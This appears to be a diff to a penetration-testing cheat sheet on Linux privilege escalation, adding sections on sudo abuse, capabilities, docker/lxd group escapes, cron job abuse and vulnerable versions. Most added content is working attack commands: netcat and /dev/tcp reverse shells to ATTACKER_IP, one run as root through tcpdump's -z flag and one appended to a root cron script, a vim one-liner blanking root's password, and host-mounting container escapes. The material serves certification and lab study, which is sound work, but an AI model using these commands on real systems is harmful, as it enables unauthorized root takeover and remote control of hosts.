@@ -8,8 +8,8 @@ category: Local root on Linux
 platforms: [linux]
 services: []
 ports: []
-tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace]
-attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083]
+tags: [privilege-escalation, enumeration, sudo, suid, cron, capabilities, kernel, ssh-keys, writable-files, path, gtfobins, wildcard, restricted-shell, rbash, credential-hunting, strace, lxd, docker, groups, ld-preload]
+attack: [T1548.001, T1068, T1053.003, T1574.007, T1552.001, T1083, T1548.003, T1611]
 summary: The checks that turn a user shell into root: sudo rights, SUID binaries, cron jobs, capabilities, writable files and PATH. Run the enumeration, then exploit the one good finding.
 references:
   - GTFOBins | https://gtfobins.github.io/
@@ -126,6 +126,26 @@ echo 'cp /bin/bash /tmp/rb; chmod 4777 /tmp/rb' >> /path/writable.sh
 openssl passwd -1 -salt x pass            # -> put root:$1$...:0:0:/root:/bin/bash
 ```
 
+## Sudo rights abuse
+
+`sudo -l` is the first thing to run on any shell — it lists what you may run as root (or another user), and `NOPASSWD` entries show without a password. Each entry escalates three ways:
+
+```bash
+sudo -l            # (root) NOPASSWD: /usr/sbin/tcpdump   <- what can I run, and as whom?
+```
+
+- **A GTFOBins escape** — most allowed binaries can spawn a shell or run a command outright: `sudo vim -c ':!/bin/sh'`, `sudo awk 'BEGIN{system("/bin/sh")}'`, `sudo apt-get update -o APT::Update::Pre-Invoke::=/bin/sh`.
+- **A command-running flag on an otherwise innocent tool** — `tcpdump`'s `-z` runs a script on each rotation, as root:
+
+```bash
+printf '#!/bin/sh\nrm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc ATTACKER_IP 443 >/tmp/f\n' > /tmp/.x && chmod +x /tmp/.x
+sudo tcpdump -ln -i eth0 -w /dev/null -W 1 -G 1 -z /tmp/.x -Z root   # fires /tmp/.x as root -> reverse shell
+```
+
+- **A relative path in the rule** — if the rule names `cat` not `/bin/cat`, combine it with **PATH abuse** (below): drop a malicious `cat` in a directory you control, then run the sudo command.
+
+Check `env_keep` in the `sudo -l` header too: if `LD_PRELOAD` or `LD_LIBRARY_PATH` survives, compile a shared object with a `setuid(0)` constructor and `sudo LD_PRELOAD=/tmp/x.so <allowed-cmd>` loads your code as root. Always give binaries their absolute path in sudoers and grant rights sparingly — the opposite is what you are hunting for.
+
 ## SUID/SGID and capabilities, in depth
 
 The SUID bit runs a binary as its owner (often root); SGID does the same for the group. Enumerate both, plus file capabilities, and the custom or unusual ones are the promising leads, not the distro defaults (`passwd`, `ping`, `sudo`).
@@ -145,13 +165,33 @@ Look each binary up on GTFOBins for the SUID escape, and keep the `-p` flag so t
 cp --no-preserve=mode ... # write primitive via SUID cp
 ```
 
-Capabilities are root's powers split into units a binary can hold without full SUID. `cap_setuid+ep` on an interpreter is instant root; `cap_dac_read_search+ep` reads any file (e.g. `/etc/shadow`); `cap_dac_override+ep` writes any file.
+Capabilities are root's powers split into units a binary can hold without full SUID. Read the value suffix: `+ep` (effective + permitted) is the exploitable form. `cap_setuid` on an interpreter is instant root; `cap_dac_read_search` reads any file (e.g. `/etc/shadow`); `cap_dac_override` writes any file.
 
 ```bash
-/usr/bin/python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'   # cap_setuid+ep
+find /usr/bin /usr/sbin /usr/local/bin /usr/local/sbin -type f -exec getcap {} \; 2>/dev/null   # caps in the usual dirs
+/usr/bin/python3 -c 'import os;os.setuid(0);os.system("/bin/sh")'   # cap_setuid+ep -> root shell
+# cap_dac_override on an editor -> blank root's password field in /etc/passwd, then su with no password:
+echo -e ':%s/^root:[^:]*:/root::/\nwq!' | /usr/bin/vim.basic -es /etc/passwd && su root
 ```
 
 GTFOBins has the full capability, SUID and sudo reference tables.
+
+## Privileged group membership
+
+Some groups (check `id`) are effectively root — a container manager or raw disk access is a password-free route to the host filesystem:
+
+- **`docker`** — mount the host into a container you control: `docker run -v /:/mnt -it alpine chroot /mnt sh` is a root shell on the host (or read `/mnt/etc/shadow`, drop an SSH key).
+- **`lxd` / `lxc`** — import any image, launch it **privileged** with the host disk mounted, and the container's root is the host's root:
+
+```bash
+lxc image import ./alpine.tar.gz --alias r00t              # (run lxd init once; defaults are fine)
+lxc init r00t p -c security.privileged=true                # privileged = no UID mapping -> container root = host root
+lxc config device add p hostdisk disk source=/ path=/mnt/root recursive=true
+lxc start p && lxc exec p /bin/sh                          # /mnt/root is the whole host filesystem, writable as root
+```
+
+- **`disk`** — full access to block devices in `/dev`; `debugfs /dev/sda1` reads and writes the entire filesystem (grab `/etc/shadow`, add a user).
+- **`adm`** — read everything in `/var/log`; not root, but a rich source of leaked credentials and a map of what runs when.
 
 ## PATH abuse
 
@@ -168,6 +208,25 @@ echo 'cp /bin/bash /tmp/rb; chmod 4777 /tmp/rb' > ls && chmod +x ls   # a fake "
 
 The check that pays off: find a directory you can write to that lies in the PATH of something running as root, then plant a binary named exactly like one it calls without a full path.
 
+## Cron job abuse
+
+Cron runs scheduled jobs, often as root, and the usual weak link is a **world-writable script a root job executes** — you may not be able to read root's crontab, but its effect is visible. Spot the job, confirm its command and user, then make it run your payload:
+
+```bash
+find / -path /proc -prune -o -type f -perm -o+w 2>/dev/null   # a world-writable *.sh under /opt, /dmz-backups, ...
+ls -la /dmz-backups/                                          # files appearing on a fixed interval = a job firing
+./pspy64 -pf -i 1000                                          # watch /proc: the exact command, its UID and cadence
+```
+
+Once [pspy](/cpts/#tool-pspy) shows a root-owned script you can write to, **back it up first**, then append a reverse shell *after* the existing commands (so the job still succeeds) and catch it within one interval:
+
+```bash
+cp backup.sh /tmp/backup.sh.bak
+echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' >> backup.sh   # runs as root on the next tick
+```
+
+A misread schedule — `*/3 * * * *` (every three minutes) where the admin meant `0 */3` (every three hours) — means you often wait only minutes. If the job runs a command over an unquoted `*`, use **Wildcard abuse** below instead.
+
 ## Wildcard abuse (cron + tar)
 
 When a privileged script runs a command with an unquoted `*`, the shell expands the wildcard to the filenames in that directory **before** the command sees them — so a file whose *name* is an option is parsed as a flag, not as data. The classic is a backup job like `tar -zcf backup.tar.gz *`, because `tar`'s `--checkpoint-action=exec=` runs an arbitrary command:
@@ -181,6 +240,17 @@ touch -- '--checkpoint-action=exec=sh runme.sh'
 ```
 
 The same idea drives other tools over a writable wildcard directory: `chown`/`chmod --reference=file` (clone another file's owner/mode), `rsync -e`, `7z`/`zip` listfiles, and more. Pair it with [pspy](/cpts/#tool-pspy) to confirm the job, its wildcard and its user first.
+
+## Vulnerable service versions
+
+A privileged service or SUID program pinned at a known-bad version is a ready-made exploit. Record versions during enumeration and search for a public PoC rather than reinventing one: a SUID `screen-4.5.0` (an `ld.so.preload` overwrite), `pkexec` (PwnKit, CVE-2021-4034), `sudo` < 1.9.5p2 (Baron Samedit, CVE-2021-3156) and the running kernel are the usual suspects.
+
+```bash
+screen -v; pkexec --version; sudo -V | head -1               # pin the exact versions
+searchsploit <service> <version>                             # find a matching public exploit
+```
+
+Prefer a configuration win over a memory-corruption or kernel exploit, which can crash the host — see [searchsploit](/cpts/#tool-searchsploit) and [linux-exploit-suggester](/cpts/#tool-linux-exploit-suggester).
 
 ## Escaping a restricted shell
 
